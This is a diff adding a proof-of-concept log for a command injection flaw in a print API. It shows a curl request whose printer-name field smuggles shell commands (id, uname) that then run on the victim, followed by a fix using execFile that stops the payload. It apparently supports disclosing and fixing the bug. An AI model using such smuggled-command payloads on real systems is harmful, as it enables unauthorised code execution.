@@ -1,0 +1,12 @@
+[+] injected command executed, output: uid=1000(user) gid=1000(user) [redacted]
+[+] file-name vector executed: uid=1000(user) gid=1000(user) [redacted]
+
+--- end-to-end: victim print API (server.js), attacker sends one HTTP request
+$ curl -G http://127.0.0.1:18631/print --data-urlencode 'printer=Office_HP; id > /tmp/unix-print-pwned; uname -a >> /tmp/unix-print-pwned #'
+queued
+$ cat /tmp/unix-print-pwned    (on victim)
+uid=1000(user) gid=1000(user) [redacted]
+Linux [host] 6.14.4-arch1-2 ... x86_64 GNU/Linux
+
+--- proposed fix (execFile, argv) with the same payload
+[+] fixed: payload treated as a literal printer name, nothing executed
